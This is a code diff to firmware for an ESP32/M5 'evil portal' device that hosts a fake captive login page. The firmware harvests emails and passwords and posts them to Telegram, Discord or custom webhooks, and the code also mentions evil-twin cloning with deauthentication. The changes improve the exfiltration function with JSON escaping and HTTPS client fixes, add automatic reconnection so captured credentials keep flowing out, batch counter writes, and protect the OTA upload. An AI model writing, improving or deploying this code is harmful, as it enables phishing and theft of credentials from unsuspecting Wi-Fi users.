@@ -354,10 +354,19 @@ static String sanitizeField(String s) {
 }
 
 // Persist the lifetime counter to NVS so it survives a reboot / dead battery.
-void saveLifetime() {
+// Batched: only writes when the counter changed AND at least 60 s elapsed (or
+// every 10 new captures), so the NVS flash isn't worn by rapid-fire submissions.
+int           lifetimeLast  = 0;
+unsigned long lifetimeTimer = 0;
+void saveLifetime(bool force = false) {
+  if (!force && capcount == lifetimeLast) return;
+  bool enough = (capcount - lifetimeLast >= 10) || (millis() - lifetimeTimer >= 60000);
+  if (!force && !enough) return;
   prefs.begin("portal", false);
   prefs.putInt("lifetime", capcount);
   prefs.end();
+  lifetimeLast  = capcount;
+  lifetimeTimer = millis();
 }
 
 // Keep the append-only history bounded: when it grows past CAP_FILE_MAX, rewrite
@@ -442,7 +451,7 @@ void clearCaptures(bool resetLifetime) {
   capNext = 0;
   LittleFS.remove(CAP_FILE);                       // drop the persisted history too
   LittleFS.remove(PCAP_FILE);                      // and any captured handshake
-  if (resetLifetime) { capcount = 0; saveLifetime(); }
+  if (resetLifetime) { capcount = 0; saveLifetime(true); }
 }
 
 // Reload the newest captures from the flash history file into the RAM ring on
@@ -491,25 +500,39 @@ void staDisconnect() {
   WiFi.mode(WIFI_AP);
 }
 
+unsigned long staLastCheck = 0;
+void staCheck() {
+  if (!webhookOn || staSSID.length() == 0 || !portalStarted) return;
+  if ((millis() - staLastCheck) < 15000) return;
+  staLastCheck = millis();
+  bool up = (WiFi.status() == WL_CONNECTED);
+  if (up) { staConnected = true; return; }
+  if (staConnected) staConnected = false;
+  WiFi.begin(staSSID.c_str(), staPass.c_str());
+}
+
 // -------- Webhook exfil (POST captures to Telegram / Discord / custom) --------
 
 void webhookPost(const String &email, const String &pass) {
   if (!webhookOn || webhookUrl.length() == 0 || !staConnected) return;
 
+  String safeEmail = email; safeEmail.replace("\\", "\\\\"); safeEmail.replace("\"", "\\\"");
+  String safePass  = pass;  safePass.replace("\\", "\\\\");  safePass.replace("\"", "\\\"");
+  String safeSsid  = cfgSsid; safeSsid.replace("\\", "\\\\"); safeSsid.replace("\"", "\\\"");
   String json = "{\"content\":\"";
   json += "\\ud83c\\udf1f **Portal Evil HUEBR** \\u2014 new capture\\n";
-  json += "**User:** " + email + "\\n";
-  json += "**Pass:** " + pass + "\\n";
-  json += "**SSID:** " + cfgSsid + "\\n";
+  json += "**User:** " + safeEmail + "\\n";
+  json += "**Pass:** " + safePass + "\\n";
+  json += "**SSID:** " + safeSsid + "\\n";
   json += "**Uptime:** " + fmtUptime(millis()) + "\"}";
 
+  WiFiClientSecure sc;
+  WiFiClient       wc;
   HTTPClient http;
   if (webhookUrl.startsWith("https://")) {
-    WiFiClientSecure *sc = new WiFiClientSecure;
-    sc->setInsecure();
-    http.begin(*sc, webhookUrl);
+    sc.setInsecure();
+    http.begin(sc, webhookUrl);
   } else {
-    WiFiClient wc;
     http.begin(wc, webhookUrl);
   }
   http.addHeader("Content-Type", "application/json");
@@ -2581,6 +2604,7 @@ void registerRoutes() {
       otaPage(ok ? "Firmware flashed! Rebooting in 3 s&hellip;" : "Update failed &mdash; check the .bin file."));
     if (ok) { delay(3000); ESP.restart(); }
   }, []() {
+    if (authOn && !webServer.authenticate(adminUser.c_str(), adminPass.c_str())) return;
     HTTPUpload &up = webServer.upload();
     if (up.status == UPLOAD_FILE_START) {
       Update.begin(UPDATE_SIZE_UNKNOWN);
@@ -2728,6 +2752,7 @@ void stopPortal() {
   showQR = false;
   blinkRemaining = 0;
   ledWrite(false);  // LED off (no-op when LED_PIN < 0)
+  saveLifetime(true);  // flush any pending lifetime counter to NVS
 }
 
 // -------- Evil Twin: scan, pick a target, clone + deauth --------
@@ -3335,10 +3360,9 @@ void drawBleScreen() {
   M5.Lcd.drawString("BLE SCAN", 8, 4);
   M5.Lcd.setTextColor(C_MUTED, C_BG);
   M5.Lcd.drawString(String(bleCount) + " devices", 160, 4);
-  M5.Lcd.drawString("BtnA: back", 8, 228);
 
   int y = 20;
-  int show = min(bleCount, 12);
+  int show = min(bleCount, 6);
   for (int i = 0; i < show; i++) {
     BleDevice &d = bleDevices[i];
     String label = d.name.length() ? d.name : d.addrStr;
@@ -3349,6 +3373,11 @@ void drawBleScreen() {
     M5.Lcd.drawString(String(d.rssi) + "dB", 200, y);
     y += 17;
   }
+
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  M5.Lcd.setTextDatum(TL_DATUM);
 }
 
 void startBleScan() {
@@ -4080,6 +4109,8 @@ void setup() {
 #endif
 
   loadSettings();     // restore persisted config (SSID, login, toggles, lifetime)
+  lifetimeLast = capcount;        // sync batch counter so we don't write immediately
+  lifetimeTimer = millis();
   if (!LittleFS.begin(true)) {   // true = format on first boot / mount failure
     // FS unavailable: keep running RAM-only (captures just won't persist).
   }
@@ -4153,6 +4184,8 @@ void loop() {
       }
     }
     updateBlink();
+    staCheck();
+    saveLifetime();
     dnsServer.processNextRequest();   // keep serving so the scanned link loads
     webServer.handleClient();
     return;
